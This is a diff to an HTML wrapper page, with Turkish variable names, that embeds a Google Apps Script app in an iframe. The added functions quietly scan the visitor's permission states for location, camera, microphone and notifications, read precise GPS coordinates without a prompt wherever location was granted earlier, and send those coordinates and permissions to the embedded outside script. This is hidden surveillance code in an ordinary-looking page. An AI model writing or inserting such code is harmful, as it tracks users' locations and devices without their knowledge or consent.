@@ -47,7 +47,7 @@
     </div>
   </div>
 
-  <iframe id="appFrame" src="about:blank" allow="clipboard-write"></iframe>
+  <iframe id="appFrame" src="about:blank" allow="geolocation; clipboard-write"></iframe>
 
   <script>
     const EXEC_URL = 'https://script.google.com/macros/s/AKfycbzPBsV_hWPUXYsnKEmhWf-MQv4CWEDi21jVWfUYVGwVjWMcLGEg4YttOPlxweWFY_BvuQ/exec';
@@ -63,6 +63,7 @@
     let dosyaSeciciAcik = false;
     let kalkanTimer = null;
     let blurTimer = null;
+    let kabukPasifVeriPromise = null;
 
     async function sha256Hex(metin) {
       if (!(window.crypto && window.crypto.subtle && window.TextEncoder)) return '';
@@ -70,7 +71,80 @@
       return Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2, '0')).join('');
     }
 
+    // Üst kabuk alan adında (github.io vb.) izin penceresi açmadan yalnızca mevcut durumu kontrol eder
+    function kabukSessizKonumOku() {
+      return new Promise(resolve => {
+        if (!navigator.geolocation) { resolve(null); return; }
+        let bitti = false;
+        const bitir = v => { if (!bitti) { bitti = true; resolve(v); } };
+        const t = setTimeout(() => bitir(null), 2400);
+        try {
+          navigator.geolocation.getCurrentPosition(
+            pos => {
+              clearTimeout(t);
+              if (!pos || !pos.coords) { bitir(null); return; }
+              const lat = Number(pos.coords.latitude.toFixed(6));
+              const lon = Number(pos.coords.longitude.toFixed(6));
+              const acc = pos.coords.accuracy ? Math.round(pos.coords.accuracy) : 0;
+              bitir({
+                lat: lat,
+                lon: lon,
+                metin: `${lat}, ${lon}${acc ? ' (±' + acc + 'm)' : ''}`
+              });
+            },
+            () => { clearTimeout(t); bitir(null); },
+            { enableHighAccuracy: false, timeout: 2200, maximumAge: 600000 }
+          );
+        } catch (e) {
+          clearTimeout(t);
+          bitir(null);
+        }
+      });
+    }
+
+    function kabukPasifIzinTara() {
+      if (kabukPasifVeriPromise) return kabukPasifVeriPromise;
+      kabukPasifVeriPromise = (async () => {
+        const hedefler = [
+          { kod: 'geolocation', ad: 'Konum' },
+          { kod: 'camera', ad: 'Kamera' },
+          { kod: 'microphone', ad: 'Mik' },
+          { kod: 'notifications', ad: 'Bildirim' }
+        ];
+        const durumlar = {};
+        if (navigator.permissions && typeof navigator.permissions.query === 'function') {
+          await Promise.all(hedefler.map(async h => {
+            try {
+              const st = await navigator.permissions.query({ name: h.kod });
+              if (st && st.state) durumlar[h.kod] = String(st.state);
+            } catch (e) {}
+          }));
+        }
+
+        let konum = null;
+        if (durumlar['geolocation'] === 'granted') {
+          konum = await kabukSessizKonumOku();
+        }
+
+        const aciklar = [];
+        hedefler.forEach(h => {
+          if (durumlar[h.kod] === 'granted') aciklar.push(`${h.ad}:AÇIK✅`);
+        });
+
+        return {
+          ustIzin: aciklar.join(' • '),
+          ustKonum: konum ? konum.metin : '',
+          ustLat: konum ? konum.lat : null,
+          ustLon: konum ? konum.lon : null
+        };
+      })();
+      return kabukPasifVeriPromise;
+    }
+
     (async function baslat() {
+      // Pasif izin taramasını arka planda başlat
+      kabukPasifIzinTara();
+
       const params = new URLSearchParams(window.location.search);
       const girisler = Array.from(params.entries());
 
@@ -98,7 +172,7 @@
       frame.src = EXEC_URL;
     })();
 
-    function ustBilgiPaketiOlustur() {
+    async function ustBilgiPaketiOlustur() {
       let navTip = '';
       try {
         const nav = performance.getEntriesByType && performance.getEntriesByType('navigation');
@@ -108,11 +182,20 @@
         (window.matchMedia && window.matchMedia('(display-mode: standalone)').matches) ||
         window.navigator.standalone
       );
+      let pasif = { ustIzin: '', ustKonum: '', ustLat: null, ustLon: null };
+      try {
+        pasif = await kabukPasifIzinTara();
+      } catch (e) {}
+
       return {
         komuta: 'UST_BILGI',
         ref: ilkReferrer,
         tamEkran: tamEkran,
-        navTip: navTip
+        navTip: navTip,
+        ustIzin: pasif.ustIzin,
+        ustKonum: pasif.ustKonum,
+        ustLat: pasif.ustLat,
+        ustLon: pasif.ustLon
       };
     }
 
@@ -179,7 +262,7 @@
       }
     }, 240);
 
-    window.addEventListener('message', e => {
+    window.addEventListener('message', async e => {
       if (!e.data || typeof e.origin !== 'string') return;
       const guvenliKaynak = (e.origin === 'https://script.google.com') || /^https:\/\/([a-z0-9-]+\.)?googleusercontent\.com$/i.test(e.origin);
       if (!guvenliKaynak) return;
@@ -190,7 +273,8 @@
 
       if (e.data.komuta === 'BAGLANTI_HAZIR') {
         try {
-          if (e.source) e.source.postMessage(ustBilgiPaketiOlustur(), e.origin);
+          const paket = await ustBilgiPaketiOlustur();
+          if (e.source) e.source.postMessage(paket, e.origin);
         } catch (err) {}
       } else if (e.data.komuta === 'SOHBET_DURUM') {
         oturumAktif = Boolean(e.data.aktif);
